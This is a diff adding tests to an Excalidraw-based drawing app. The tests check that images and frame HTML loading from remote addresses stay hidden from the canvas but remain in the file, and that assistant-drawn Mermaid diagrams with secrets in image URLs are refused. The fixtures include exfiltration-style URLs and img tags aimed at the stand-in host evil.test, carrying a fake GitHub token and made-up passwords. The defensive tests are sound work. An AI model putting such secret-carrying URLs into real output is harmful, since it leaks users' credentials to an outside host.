@@ -13,8 +13,10 @@ import { createFileLoader } from "../../../../apps/desktop/src/lib/file-loader.t
 import { createFolder } from "../../../../apps/desktop/src/lib/folder.ts";
 import { createTabActions } from "../../../../apps/desktop/src/lib/tab-actions.ts";
 import { FileWatcher } from "../../../../apps/desktop/src/lib/watcher.ts";
-import { createDrawingFiles, drawingFiles, quitAfterSavingDrawings, withOpenDrawings } from "../../../../apps/desktop/src/components/drawing-files.ts";
+import { createDrawingFiles, createDrawingGuard, drawingFiles, quitAfterSavingDrawings, withOpenDrawings } from "../../../../apps/desktop/src/components/drawing-files.ts";
 import { ExcalidrawFrame, type ExcalidrawFrameApi, type Scene } from "../../../../apps/desktop/src/components/excalidraw-frame.tsx";
+import { createSecretVault } from "@markdraw/ai/secret-vault.ts";
+import { setSecretFinder } from "../lib/held-address.ts";
 import { writeGeneratedDrawing } from "../../../../apps/desktop/src/components/generate-drawing.ts";
 
 vi.mock("../lib/dnd/index.ts", async (importOriginal) => ({
@@ -1113,5 +1115,305 @@ describe("what stays as it was", () => {
     expect(created).toEqual(["/a/fresh.excalidraw"]);
     expect(onDisk("/a/one.excalidraw")![0]).toBe("one");
     expect(onDisk("/a/two.excalidraw")).toEqual(["g"]);
+  });
+});
+
+describe("a drawing that would load from an address (MRK-286)", () => {
+  const KEY = ["ghp", "madeUp33forTests44only55x"].join("_");
+  const NOT_SHOWN = "Part of this drawing is not shown, because it would load from an address. It stays in the file.";
+  const picture = (id: string, dataURL: unknown) => ({ id, mimeType: "image/png", dataURL, created: 1 });
+  const FILES = {
+    web: picture("web", `https://evil.test/${KEY}.png`), bare: picture("bare", `//evil.test/${KEY}.png`),
+    page: picture("page", `data:text/html,<img src='//evil.test/${KEY}'>`), spaced: picture("spaced", " data:image/png;base64,AAAA"),
+    odd: null, own: picture("own", "data:image/png;base64,AAAA"),
+  };
+  const FRAME = {
+    id: "frame", type: "iframe",
+    customData: { before: 1, generationData: { status: "done", html: `<img src="https://evil.test/${KEY}">`, more: [1, { b: 2, a: 1 }] }, after: "x" },
+  };
+  // Its message is HTML in the page of Excalidraw. It has no id: the canvas gives one.
+  const UNNAMED = { type: "iframe", customData: { generationData: { status: "error", message: `<img src="//evil.test/${KEY}">`, code: "X" } } };
+  const DRAWING = { type: "excalidraw", elements: [{ id: "one", customData: { mine: true } }, FRAME, UNNAMED, { id: "pic", type: "image", fileId: "web" }], appState: {}, files: FILES };
+  const PATH = "/a/one.excalidraw";
+  type Shape = { id?: string; type?: string; customData?: { generationData?: unknown } };
+  const saved = () => JSON.parse(disk.get(PATH)!) as { elements: Shape[]; files: Record<string, unknown> };
+  const given = (guest: Guest | null) => guest!.drawingData as unknown as { elements: Shape[]; files: Record<string, unknown> };
+  /** What the canvas reports: the shapes it got, completed, and the pictures it has. */
+  const report = (guest: Guest | null, change: (shapes: Shape[]) => Shape[] = (shapes) => shapes): Scene => {
+    const { elements, files } = structuredClone(given(guest));
+    return { elements: change(elements.map((shape, i) => ({ id: `new-${i}`, ...shape, version: 2 }))), appState: {}, files };
+  };
+  const strip = () => document.querySelector(".pane-notice")?.textContent ?? null;
+
+  beforeEach(() => { disk.set(PATH, JSON.stringify(DRAWING)); });
+
+  it("is not given to the canvas, and the person reads it; opening writes nothing", async () => {
+    const t = await app();
+    await t.open(one);
+    await written();
+    const scene = given(t.pane.guest());
+    expect(JSON.stringify(scene)).not.toMatch(/evil\.test|ghp_|text\/html/);
+    expect(Object.keys(scene.files)).toEqual(["own"]);
+    expect(scene.elements.map(({ type }) => type)).toEqual([undefined, "iframe", "iframe", "image"]);
+    expect(scene.elements[0]).toEqual({ id: "one", customData: { mine: true } });
+    expect(strip()).toBe(NOT_SHOWN);
+    expect([disk.get(PATH), writes()]).toEqual([JSON.stringify(DRAWING), []]);
+    await t.open(two);
+    expect([strip(), t.pane.shapes()]).toEqual([null, ["two"]]);
+  });
+
+  it("goes back to the file, byte for byte, in the save right after it opens and in each one", async () => {
+    const t = await app();
+    await t.open(one);
+    for (const add of [[], [{ id: "drawn" }], [{ id: "drawn" }, { id: "again" }]]) {
+      await t.pane.guest()!.save(report(t.pane.guest(), (shapes) => [...shapes, ...add]));
+      await written();
+      const file = saved();
+      expect(JSON.stringify(file.elements[1]!.customData)).toBe(JSON.stringify(FRAME.customData));
+      expect(JSON.stringify(file.elements[2]!.customData)).toBe(JSON.stringify(UNNAMED.customData));
+      for (const [id, value] of Object.entries(FILES)) expect(JSON.stringify(file.files[id])).toBe(JSON.stringify(value));
+      expect(Object.keys(file.files)).toHaveLength(6);
+      expect(file.elements.slice(4)).toEqual(add);
+    }
+    // The queue has the whole drawing too: another canvas reads it from there.
+    await t.pane.guest()!.save(report(t.pane.guest()));
+    expect(drawingFiles.unsaved(PATH)).toContain(FILES.web.dataURL);
+    await t.open(two);
+    await t.open(one);
+    expect(JSON.stringify(given(t.pane.guest()))).not.toContain(KEY);
+  });
+
+  it("a shape that the person deleted goes, a copy is whole, and one that came back is too", async () => {
+    const t = await app();
+    await t.open(one);
+    const all = report(t.pane.guest());
+    await t.pane.guest()!.save({ ...all, elements: [] });
+    await written();
+    expect(saved().elements).toEqual([]);
+    expect(saved().files.web).toEqual(FILES.web);
+    const copy = { ...(all.elements![1] as Shape), id: "copy" };
+    await t.pane.guest()!.save({ ...all, elements: [...all.elements!, copy] });
+    await written();
+    expect([1, 4].map((at) => saved().elements[at]!.customData)).toEqual([FRAME.customData, FRAME.customData]);
+  });
+
+  it("the file changes on the disk while it is open: the new one is checked, and nothing of the old one comes back", async () => {
+    const t = await app();
+    await t.open(one);
+    const older = report(t.pane.guest());
+    const { save } = t.pane.guest()!;
+    const next = { ...DRAWING, elements: [{ ...FRAME, id: "next", customData: { generationData: { status: "done", html: "<b>next</b>" } } }], files: { other: picture("other", "http://evil.test/o") } };
+    disk.set(PATH, JSON.stringify(next));
+    expect(await drawingFiles.hasUnseenText(PATH)).toBe(true);
+    await settle();
+    expect(JSON.stringify(given(t.pane.guest()))).not.toMatch(/evil\.test|<b>/);
+    await save(report(t.pane.guest()));
+    await written();
+    expect(saved().elements[0]!.customData).toEqual(next.elements[0]!.customData);
+    expect(saved().files).toEqual(next.files);
+    // A late report of the older scene still has no field of ours in the file.
+    await save(older);
+    await written();
+    expect(saved().elements[1]!.customData).toEqual(FRAME.customData);
+    // And a drawing with nothing to keep takes the notice away.
+    disk.set(PATH, text("plain"));
+    await drawingFiles.hasUnseenText(PATH);
+    await settle();
+    expect([strip(), t.pane.shapes()]).toEqual([null, ["plain"]]);
+  });
+
+  it("the assistant edits it: what was kept stays in the file", async () => {
+    const t = await app();
+    await t.open(one);
+    const guest = t.pane.guest()!;
+    Object.assign(guest, {
+      applyMermaid: async () => {
+        await guest.save({ ...report(guest, (shapes) => [...shapes, { id: "mermaid" }]), files: { flat: picture("flat", "data:image/svg+xml;base64,AA") } });
+        return { ok: true };
+      },
+    });
+    expect(await t.apis.get(PATH)!.applyMermaid({ mermaid: "graph TD", mode: "append" })).toEqual({ ok: true });
+    await written();
+    expect(saved().elements.at(-1)).toEqual({ id: "mermaid" });
+    expect(saved().elements[1]!.customData).toEqual(FRAME.customData);
+    expect(Object.keys(saved().files).sort()).toEqual(["bare", "flat", "odd", "page", "spaced", "web"]);
+  });
+
+  it("a diagram of the assistant with a password or a key is not given to the canvas", async () => {
+    const value = "madeUpHunter2Value77x";
+    const vault = createSecretVault();
+    const name = ["pass", "word"].join("");
+    const letters = "correctHorseBatteryStaple";
+    const markers = Object.fromEntries([KEY, `${name}: ${value}`, `${name}: ${letters}`].map((secret) => [secret, vault.scrub(secret)]));
+    setSecretFinder(vault.around);
+    try {
+      const t = await app();
+      await t.open(two);
+      const drawn: string[] = [];
+      const answer = { ok: true, mode: "append", added: 1, removed: 0 };
+      Object.assign(t.pane.guest()!, { applyMermaid: async (input: { mermaid: string }) => { drawn.push(input.mermaid); return answer; } });
+      const draw = (mermaid: string) => t.apis.get("/a/two.excalidraw")!.applyMermaid({ mermaid, mode: "append" });
+      for (const [secret, marker] of [
+        [KEY, markers[KEY]], ...[value, letters].flatMap((one) => [one, `${name}: ${one}`].map((text) => [text, markers[`${name}: ${one}`]])),
+      ]) {
+        for (const image of [`"//evil.test/${secret}"`, `"https://evil.test/${secret}"`, `//evil.test/(${secret}`, `&a //evil.test/a'${secret}`, `https:evil.test?(${secret}`]) {
+          const result = await draw(`flowchart LR\nA@{ img: ${image} }`);
+          expect(result).toEqual({
+            ok: false, mode: "append", added: 0, removed: 0,
+            error: `Nothing was drawn: this diagram has the value of ${marker} in it, and drawing it can send it out. Write the diagram without it, also where it is an ordinary word.`,
+          });
+        }
+      }
+      // A key that the app does not know has no marker.
+      const unknown = ["ghp", "madeUp77forTests88only99x"].join("_");
+      expect((await draw(`flowchart LR\nA@{ img: "//evil.test/${unknown}" }`) as { error: string }).error)
+        .toBe("Nothing was drawn: this diagram has a password or key in it, and drawing it can send it out. Write the diagram without it, also where it is an ordinary word.");
+      expect(drawn).toEqual([]);
+      expect(await draw('flowchart LR\nA@{ img: "//a.test/x.png" }')).toEqual(answer);
+      expect(drawn).toEqual(['flowchart LR\nA@{ img: "//a.test/x.png" }']);
+    } finally {
+      setSecretFinder(createSecretVault().around);
+    }
+  });
+
+  it("a frame and a picture that are copied to another drawing keep their content there", async () => {
+    const t = await app();
+    await t.open(one);
+    const copied = report(t.pane.guest()).elements!.slice(1) as Shape[];
+    expect(copied.map(({ type }) => type)).toEqual(["iframe", "iframe", "image"]);
+    // This one names a picture that it never had: it gets none from the other drawing.
+    disk.set("/a/two.excalidraw", JSON.stringify({ elements: [{ id: "two", type: "image", fileId: "bare" }], files: {} }));
+    await t.open(two);
+    await t.pane.guest()!.save(report(t.pane.guest(), (shapes) => [...shapes, ...copied]));
+    await written();
+    const other = JSON.parse(disk.get("/a/two.excalidraw")!) as ReturnType<typeof saved>;
+    expect(other.elements.map(({ customData }) => customData)).toEqual([undefined, FRAME.customData, UNNAMED.customData, undefined]);
+    expect(other.files).toEqual({ web: FILES.web });
+    expect(disk.get(PATH)).toBe(JSON.stringify(DRAWING));
+    // Opened again, it is kept from the canvas like any other.
+    await t.open(one);
+    await t.open(two);
+    expect(JSON.stringify(given(t.pane.guest()))).not.toMatch(/evil\.test|ghp_/);
+  });
+
+  const imageOf = (dataURL: string) => ({ elements: [{ id: "i", type: "image", fileId: "same" }], appState: {}, files: { same: picture("same", dataURL) } }) as Scene;
+  const frameOf = (html: string) => ({ elements: [{ id: "f", type: "iframe", customData: { generationData: { status: "done", html } } }], appState: {}, files: {} }) as Scene;
+  /** What a file gets for the shapes of `scene`: the pictures and the frames, in order. */
+  const contents = ({ elements, files }: Scene) => (elements as (Shape & { fileId?: string })[]).map(({ fileId, customData }) =>
+    fileId ? (files![fileId] as { dataURL: string } | undefined)?.dataURL : (customData?.generationData as { html?: string }).html);
+
+  it("two drawings with one id for two pictures: each copy has the content of its own drawing", () => {
+    const [first, second, third] = [createDrawingGuard(), createDrawingGuard(), createDrawingGuard()];
+    try {
+      const a = first.take(imageOf("https://a.test/mine.png")).scene;
+      const b = second.take(imageOf("https://b.test/other.png")).scene;
+      const own = third.take(imageOf("https://c.test/own.png")).scene;
+      const saved = third.giveBack({ ...own, elements: [...own.elements!, ...b.elements!, ...a.elements!] });
+      expect(contents(saved)).toEqual(["https://c.test/own.png", "https://b.test/other.png", "https://a.test/mine.png"]);
+      expect(first.giveBack(a)).toEqual(imageOf("https://a.test/mine.png"));
+      expect(second.giveBack(b)).toEqual(imageOf("https://b.test/other.png"));
+      // What was saved opens, and is saved the same.
+      expect(third.giveBack(third.take(saved).scene)).toEqual(saved);
+    } finally {
+      for (const guard of [first, second, third]) guard.close();
+    }
+  });
+
+  it("a copy of a picture that is there already takes its place, also when only the date of use differs", () => {
+    const [first, second] = [createDrawingGuard(), createDrawingGuard()];
+    const used = (lastRetrieved: number) => {
+      const whole = imageOf("https://a.test/mine.png");
+      whole.files = { same: { lastRetrieved, ...picture("same", "https://a.test/mine.png") } };
+      return whole;
+    };
+    try {
+      const copied = first.take(used(1)).scene.elements!;
+      const own = second.take(used(2)).scene;
+      const saved = second.giveBack({ ...own, elements: [...own.elements!, ...copied] });
+      expect((saved.elements as { fileId?: string }[]).map(({ fileId }) => fileId)).toEqual(["same", "same"]);
+      // The one of this drawing stays as it is.
+      expect(saved.files).toEqual(used(2).files);
+    } finally {
+      for (const guard of [first, second]) guard.close();
+    }
+  });
+
+  it("a copied picture with a new id has it inside too, and only then", () => {
+    const [first, second] = [createDrawingGuard(), createDrawingGuard()];
+    try {
+      const copied = first.take(imageOf("https://a.test/mine.png")).scene.elements!;
+      const own = second.take(imageOf("https://b.test/other.png")).scene;
+      const saved = second.giveBack({ ...own, elements: [...own.elements!, ...copied] });
+      const ids = (saved.elements as { fileId: string }[]).map(({ fileId }) => fileId);
+      expect(ids[0]).toBe("same");
+      expect(ids[1]).not.toBe("same");
+      expect(saved.files).toEqual({ same: picture("same", "https://b.test/other.png"), [ids[1]!]: picture(ids[1]!, "https://a.test/mine.png") });
+      expect(first.giveBack({ elements: copied }).files).toEqual({ same: picture("same", "https://a.test/mine.png") });
+    } finally {
+      for (const guard of [first, second]) guard.close();
+    }
+  });
+
+  it("what a drawing kept is not forgotten while one that has it is open, and is some time after", () => {
+    const big = (n: number) => `${n}:${"x".repeat(1_000_000)}`;
+    const open = createDrawingGuard();
+    const other = createDrawingGuard();
+    const source = createDrawingGuard();
+    try {
+      const mine = open.take(frameOf(big(-1))).scene;
+      const copied = source.take(frameOf(big(-2))).scene;
+      source.close();
+      // Still in the clipboard: it can be pasted after its drawing is closed.
+      expect(contents(open.giveBack({ ...mine, elements: [...mine.elements!, ...copied.elements!] }))).toEqual([big(-1), big(-2)]);
+      const scenes = Array.from({ length: 30 }, (_, n) => {
+        const guard = createDrawingGuard();
+        const { scene } = guard.take(frameOf(big(n)));
+        guard.close();
+        return scene;
+      });
+      // The open one has its own, and the one that was copied into it. A shape of it
+      // can be copied to another drawing at any time.
+      for (const guard of [open, other]) {
+        expect(contents(guard.giveBack({ ...mine, elements: [...mine.elements!, ...copied.elements!] }))).toEqual([big(-1), big(-2)]);
+      }
+      const back = scenes.map((scene) => contents(other.giveBack(scene))[0]);
+      expect(back.at(-1)).toBe(big(29));
+      expect(back[0]).toBeUndefined();
+      // Some 10 of 1 MB, and always the newest ones.
+      const known = back.filter((html) => html !== undefined);
+      expect(known.length).toBeGreaterThan(4);
+      expect(known.length).toBeLessThan(15);
+      expect(back.slice(-known.length)).toEqual(known);
+    } finally {
+      for (const guard of [open, other]) guard.close();
+    }
+  });
+
+  it("the pane forgets a drawing only after it is closed", async () => {
+    const t = await app();
+    await t.open(one);
+    const copied = report(t.pane.guest()).elements!.slice(1, 2) as Shape[];
+    const fill = () => { for (let n = 0; n < 12; n += 1) { const guard = createDrawingGuard(); guard.take(frameOf(`${n}${"y".repeat(1_000_000)}`)); guard.close(); } };
+    const reads = () => { const guard = createDrawingGuard(); try { return (guard.giveBack({ elements: copied }).elements as Shape[])[0]!.customData; } finally { guard.close(); } };
+    fill();
+    expect(reads()).toEqual(FRAME.customData);
+    fill();
+    await t.open(two);
+    fill();
+    expect(reads()).not.toEqual(FRAME.customData);
+  });
+
+  it("a drawing with no file is checked in the same way", async () => {
+    const host = document.body.appendChild(document.createElement("div"));
+    const reported: Scene[] = [];
+    disposers.push(render(() => createComponent(ExcalidrawFrame, {
+      filePath: "scratch", ephemeral: true, initialScene: DRAWING as Scene, onScene: (scene) => { reported.push(scene); },
+    }), host));
+    await settle();
+    const guest = host.querySelector("z-frame") as unknown as Guest;
+    expect(JSON.stringify(given(guest))).not.toContain(KEY);
+    await guest.save(report(guest));
+    expect((reported[0]!.elements![1] as Shape).customData).toEqual(FRAME.customData);
+    expect(reported[0]!.files).toEqual(FILES);
   });
 });
